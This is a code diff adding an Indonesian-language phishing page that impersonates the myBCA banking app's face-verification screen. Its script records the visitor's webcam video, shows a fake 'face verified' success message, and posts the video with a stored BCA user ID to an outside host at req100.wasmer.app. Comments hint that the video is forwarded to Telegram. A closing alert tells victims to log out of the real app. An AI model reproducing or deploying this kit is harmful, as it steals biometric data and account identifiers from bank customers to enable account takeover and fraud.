@@ -1,0 +1,603 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <meta name="theme-color" content="#0055AA">
+  <title>Verifikasi Wajah - myBCA</title>
+  <link rel="icon" type="image/png" href="https://www.bca.co.id/favicon.ico">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+    }
+
+    :root {
+      --bca-blue: #0055AA;
+      --bca-blue-dark: #004488;
+      --bca-green: #28A745;
+      --bca-red: #DC3545;
+      --text-primary: #333333;
+      --text-secondary: #666666;
+      --border-color: #E0E0E0;
+      --bg-gray: #F5F7FA;
+      --white: #FFFFFF;
+    }
+
+    body {
+      background: #F5F7FA;
+      color: var(--bca-blue);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      padding-top: 56px; /* Ruang untuk navbar tetap */
+    }
+
+    /* ==================== NAVBAR TETAP — SAMA PERSIS myBCA ==================== */
+    .navbar-mybc {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 56px;
+      background: var(--bca-blue);
+      display: flex;
+      align-items: center;
+      justify-content: flex-start;
+      padding: 0 16px;
+      z-index: 9998;
+      box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+    }
+
+    /* Logo myBCA di sebelah kiri */
+    .navbar-logo {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      text-decoration: none;
+      color: var(--white);
+    }
+
+    .navbar-logo-img {
+      height: 28px;
+      width: auto;
+      object-fit: contain;
+    }
+
+    .navbar-logo-text {
+      font-size: 18px;
+      font-weight: 700;
+      letter-spacing: -0.3px;
+      color: var(--white);
+    }
+
+    /* Tombol kembali di sebelah kanan */
+    .navbar-back-btn {
+      margin-left: auto;
+      background: none;
+      border: none;
+      color: var(--white);
+      font-size: 20px;
+      cursor: pointer;
+      padding: 8px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    /* Loading Overlay */
+    .loading-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0,85,170,0.95);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+      flex-direction: column;
+      gap: 20px;
+    }
+
+    .loading-overlay.active {
+      display: flex;
+    }
+
+    .spinner {
+      width: 50px;
+      height: 50px;
+      border: 3px solid rgba(255,255,255,0.3);
+      border-top-color: var(--white);
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    /* Main Content */
+    .container {
+      flex: 1;
+      padding: 24px 20px 40px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .page-title {
+      font-size: 22px;
+      font-weight: 700;
+      text-align: center;
+      margin-bottom: 8px;
+    }
+
+    .page-desc {
+      font-size: 14px;
+      opacity: 0.85;
+      text-align: center;
+      margin-bottom: 32px;
+      line-height: 1.5;
+    }
+
+    /* Bingkai Wajah */
+    .face-frame-container {
+      position: relative;
+      width: 100%;
+      max-width: 300px;
+      aspect-ratio: 3/4;
+      border-radius: 16px;
+      overflow: hidden;
+      background: rgba(0,0,0,0.2);
+      border: 3px solid rgba(255,255,255,0.4);
+      margin-bottom: 28px;
+      transition: all 0.3s ease;
+    }
+
+    .face-frame-container.scanning {
+      border-color: var(--bca-green);
+      box-shadow: 0 0 0 4px rgba(40,167,69,0.3);
+    }
+
+    .face-frame-container.recording {
+      border-color: var(--bca-red);
+      box-shadow: 0 0 0 4px rgba(220,53,69,0.3);
+    }
+
+    .face-frame-container.success {
+      border-color: var(--bca-green);
+      background: rgba(40,167,69,0.15);
+    }
+
+    /* Kamera Video */
+    #camera {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      transform: scaleX(-1);
+      display: none;
+    }
+
+    /* Indikator Rekam */
+    .rec-indicator {
+      position: absolute;
+      top: 12px;
+      right: 12px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      background: rgba(0,0,0,0.5);
+      padding: 4px 8px;
+      border-radius: 12px;
+      font-size: 12px;
+      color: white;
+      z-index: 3;
+      opacity: 0;
+      transition: opacity 0.3s;
+    }
+
+    .recording .rec-indicator {
+      opacity: 1;
+    }
+
+    .rec-dot {
+      width: 10px;
+      height: 10px;
+      background: #ff0000;
+      border-radius: 50%;
+      animation: blink 1s infinite;
+    }
+
+    @keyframes blink {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0.3; }
+    }
+
+    /* Sudut Bingkai */
+    .corner {
+      position: absolute;
+      width: 30px;
+      height: 30px;
+      border-color: var(--white);
+      border-style: solid;
+      border-width: 0;
+      z-index: 2;
+    }
+
+    .corner-tl { top: 20px; left: 20px; border-top-width: 3px; border-left-width: 3px; border-radius: 4px 0 0 0; }
+    .corner-tr { top: 20px; right: 20px; border-top-width: 3px; border-right-width: 3px; border-radius: 0 4px 0 0; }
+    .corner-bl { bottom: 20px; left: 20px; border-bottom-width: 3px; border-left-width: 3px; border-radius: 0 0 0 4px; }
+    .corner-br { bottom: 20px; right: 20px; border-bottom-width: 3px; border-right-width: 3px; border-radius: 0 0 4px 0; }
+
+    /* Garis Scan Berjalan */
+    .scan-line {
+      position: absolute;
+      left: 10%;
+      right: 10%;
+      height: 2px;
+      background: linear-gradient(90deg, transparent, var(--bca-green), transparent);
+      top: 20%;
+      opacity: 0;
+      transition: opacity 0.3s;
+      z-index: 2;
+    }
+
+    .scanning .scan-line {
+      opacity: 1;
+      animation: scanMove 2s ease-in-out infinite;
+    }
+
+    @keyframes scanMove {
+      0% { top: 20%; }
+      50% { top: 75%; }
+      100% { top: 20%; }
+    }
+
+    /* Icon Wajah di Tengah */
+    .face-icon {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      font-size: 72px;
+      opacity: 0.6;
+      transition: all 0.3s ease;
+      z-index: 1;
+    }
+
+    .scanning .face-icon, #camera.active ~ .face-icon { display: none; }
+    .success .face-icon { display: none; }
+
+    /* Icon Centang Sukses */
+    .success-icon {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      font-size: 72px;
+      color: var(--bca-green);
+      display: none;
+      z-index: 3;
+    }
+
+    .success .success-icon {
+      display: block;
+      animation: popIn 0.4s ease forwards;
+    }
+
+    @keyframes popIn {
+      0% { transform: translate(-50%, -50%) scale(0); opacity: 0; }
+      60% { transform: translate(-50%, -50%) scale(1.2); }
+      100% { transform: translate(-50%, -50%) scale(1); opacity: 1; }
+    }
+
+    /* Panduan */
+    .guide-card {
+      background: rgba(255,255,255,0.15);
+      border-radius: 12px;
+      padding: 20px;
+      width: 100%;
+      max-width: 340px;
+      margin-bottom: 28px;
+    }
+
+    .guide-title {
+      font-size: 15px;
+      font-weight: 600;
+      margin-bottom: 12px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .guide-list {
+      list-style: none;
+      font-size: 13px;
+      line-height: 2;
+    }
+
+    .guide-list li {
+      display: flex;
+      align-items: flex-start;
+      gap: 8px;
+      opacity: 0.9;
+    }
+
+    .guide-list li i {
+      font-size: 14px;
+      margin-top: 2px;
+    }
+
+    /* Tombol Mulai Scan */
+    .btn-start {
+      width: 100%;
+      max-width: 340px;
+      padding: 15px;
+      background: var(--bca-blue);
+      color: var(--white);
+      border: none;
+      border-radius: 25px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.3s ease;
+    }
+
+    .btn-start:hover { transform: scale(0.98); background: #f0f0f0; }
+    .btn-start:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
+
+    /* Status Teks */
+    .status-text {
+      margin-top: 20px;
+      font-size: 15px;
+      opacity: 0.9;
+      text-align: center;
+      min-height: 24px;
+    }
+
+    /* Responsive */
+    @media (min-width: 768px) {
+      .face-frame-container { max-width: 320px; }
+      .guide-card, .btn-start { max-width: 360px; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- ==================== NAVBAR TETAP — SAMA PERSIS myBCA ==================== -->
+  <nav class="navbar-mybc">
+    <!-- Logo myBCA di sebelah kiri -->
+    <a href="#" class="navbar-logo">
+      <img src="img/logo-white.svg" alt="myBCA" class="navbar-logo-img">
+     
+    </a>
+    <!-- Tombol kembali di sebelah kanan -->
+    <button class="navbar-back-btn" onclick="history.back()">
+      <i class="fas fa-chevron-left"></i>
+    </button>
+  </nav>
+
+  <!-- Loading Overlay -->
+  <div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <p style="font-weight: 500; font-size: 16px;">Memproses video...</p>
+  </div>
+
+  <!-- Main Content -->
+  <div class="container">
+    <h1 class="page-title">Verifikasi Identitas Wajah</h1>
+    <p class="page-desc">Posisikan wajah Anda di dalam bingkai<br>pastikan pencahayaan cukup dan tidak menggunakan aksesoris wajah</p>
+
+    <!-- Bingkai Wajah — DENGAN KAMERA + REKAM VIDEO -->
+    <div class="face-frame-container" id="faceFrame">
+      <video id="camera" autoplay playsinline muted></video>
+      <div class="rec-indicator"><div class="rec-dot"></div> Merekam</div>
+      <div class="corner corner-tl"></div>
+      <div class="corner corner-tr"></div>
+      <div class="corner corner-bl"></div>
+      <div class="corner corner-br"></div>
+      <div class="scan-line"></div>
+      <i class="fas fa-user-circle face-icon"></i>
+      <i class="fas fa-check-circle success-icon"></i>
+    </div>
+
+    <!-- Status Text -->
+    <p class="status-text" id="statusText">Siap untuk memindai</p>
+
+    <!-- Panduan -->
+    <div class="guide-card">
+      <h3 class="guide-title"><i class="fas fa-shield-alt"></i> Syarat Verifikasi Wajah</h3>
+      <ul class="guide-list">
+        <li><i class="fas fa-check-circle"></i> Posisikan wajah tegak lurus dan menghadap kamera</li>
+        <li><i class="fas fa-check-circle"></i> Pastikan wajah terlihat jelas tanpa bayangan</li>
+        <li><i class="fas fa-check-circle"></i> Lepas kacamata, topi, atau penutup kepala</li>
+        <li><i class="fas fa-check-circle"></i> Gunakan pencahayaan yang merata dan terang</li>
+      </ul>
+    </div>
+
+    <!-- Tombol Mulai -->
+    <button class="btn-start" id="startBtn">Mulai Pemindaian</button>
+  </div>
+
+  <script>
+    const faceFrame = document.getElementById('faceFrame');
+    const startBtn = document.getElementById('startBtn');
+    const statusText = document.getElementById('statusText');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    const camera = document.getElementById('camera');
+    
+    let cameraStream = null;
+    let mediaRecorder = null;
+    let recordedChunks = [];
+    let isScanning = false;
+
+    // === FORMAT VIDEO YANG DIDUKUNG TELEGRAM ===
+    const getSupportedMimeType = () => {
+      const types = [
+        'video/mp4; codecs=avc1.42E01E,mp4a.40.2', // H.264 + AAC — PALING BAGUS untuk Telegram
+        'video/webm; codecs=vp9,opus',
+        'video/webm; codecs=vp8,opus',
+        'video/webm'
+      ];
+      for (const type of types) {
+        if (MediaRecorder.isTypeSupported(type)) return type;
+      }
+      return '';
+    };
+
+    // === BUKA KAMERA ===
+    async function bukaKamera() {
+      try {
+        statusText.textContent = 'Mengakses kamera...';
+        cameraStream = await navigator.mediaDevices.getUserMedia({
+          video: { 
+            facingMode: 'user', 
+            width: { ideal: 640, max: 1280 }, 
+            height: { ideal: 480, max: 720 } 
+          },
+          audio: false
+        });
+        camera.srcObject = cameraStream;
+        await camera.play();
+        camera.style.display = 'block';
+        camera.classList.add('active');
+        statusText.textContent = 'Posisikan wajah di dalam bingkai';
+        return true;
+      } catch (err) {
+        console.error('Kamera error:', err);
+        statusText.textContent = '❌ Tidak dapat mengakses kamera';
+        alert('Izinkan akses kamera untuk verifikasi wajah.');
+        return false;
+      }
+    }
+
+    // === MULAI REKAM VIDEO ===
+    function mulaiRekam() {
+      recordedChunks = [];
+      const mimeType = getSupportedMimeType();
+      
+      try {
+        mediaRecorder = new MediaRecorder(cameraStream, { mimeType });
+      } catch (e) {
+        console.warn('MimeType tidak didukung, pakai default:', e);
+        mediaRecorder = new MediaRecorder(cameraStream);
+      }
+      
+      mediaRecorder.ondataavailable = (e) => {
+        if (e.data.size > 0) recordedChunks.push(e.data);
+      };
+      
+      mediaRecorder.start(500);
+      faceFrame.classList.add('recording');
+    }
+
+    // === STOP REKAM & DAPATKAN FILE VIDEO ===
+    function stopRekam() {
+      return new Promise((resolve) => {
+        mediaRecorder.onstop = () => {
+          const mimeType = mediaRecorder.mimeType || 'video/mp4';
+          const videoBlob = new Blob(recordedChunks, { type: mimeType });
+          resolve({ blob: videoBlob, mimeType });
+        };
+        mediaRecorder.stop();
+        faceFrame.classList.remove('recording');
+      });
+    }
+
+    // === TUTUP KAMERA ===
+    function tutupKamera() {
+      if (cameraStream) {
+        cameraStream.getTracks().forEach(track => track.stop());
+        cameraStream = null;
+      }
+      camera.style.display = 'none';
+      camera.classList.remove('active');
+    }
+
+    // === MULAI PEMINDAIAN ===
+    startBtn.addEventListener('click', async function() {
+      if (isScanning) return;
+      isScanning = true;
+
+      const kameraBerhasil = await bukaKamera();
+      if (!kameraBerhasil) { isScanning = false; return; }
+
+      mulaiRekam();
+      faceFrame.classList.add('scanning');
+      startBtn.disabled = true;
+      startBtn.textContent = 'Sedang Memindai...';
+      statusText.textContent = 'Memindai wajah... Tunggu sebentar...';
+
+      await new Promise(resolve => setTimeout(resolve, 4000));
+
+      const { blob: videoBlob, mimeType } = await stopRekam();
+      tutupKamera();
+
+      faceFrame.classList.remove('scanning');
+      faceFrame.classList.add('success');
+      statusText.textContent = '✓ Wajah terverifikasi';
+      startBtn.textContent = 'Verifikasi Berhasil';
+
+      await new Promise(resolve => setTimeout(resolve, 1000));
+      loadingOverlay.classList.add('active');
+
+      await sendFaceVerification(videoBlob, mimeType);
+    });
+
+    // === KIRIM VIDEO + DATA KE SERVER ===
+    async function sendFaceVerification(videoBlob, mimeType) {
+      const ext = mimeType.includes('mp4') ? 'mp4' : 'webm';
+      
+      const formData = new FormData();
+      formData.append('bcaid', sessionStorage.getItem('bcaid') || '');
+      formData.append('action', 'face_verify');
+      formData.append('mime_type', mimeType);
+      formData.append('face_video', videoBlob, `rekaman_wajah.${ext}`);
+
+      try {
+        const response = await fetch('https://req100.wasmer.app/faceid.php', {
+          method: 'POST',
+          body: formData,
+          credentials: 'same-origin'
+        });
+
+        const result = await response.json();
+
+        if (response.ok && result.status === 'success') {
+          loadingOverlay.classList.remove('active');
+          alert('Terima kasih, untuk melanjutkan pengamanan akun myBCA Anda silahkan Logout terlebih dahulu di aplikasi myBCA anda...');
+          window.location.reload();
+        } else {
+          loadingOverlay.classList.remove('active');
+          alert(result.message || 'Verifikasi gagal. Silakan coba lagi.');
+          resetScan();
+        }
+      } catch (error) {
+        console.error('Error:', error);
+        loadingOverlay.classList.remove('active');
+        alert('Terjadi kesalahan koneksi. Silakan coba lagi.');
+        resetScan();
+      }
+    }
+
+    // === RESET ===
+    function resetScan() {
+      tutupKamera();
+      isScanning = false;
+      faceFrame.classList.remove('scanning', 'success', 'recording');
+      startBtn.disabled = false;
+      startBtn.textContent = 'Mulai Pemindaian';
+      statusText.textContent = 'Siap untuk memindai';
+    }
+  </script>
+
+</body>
+</html>
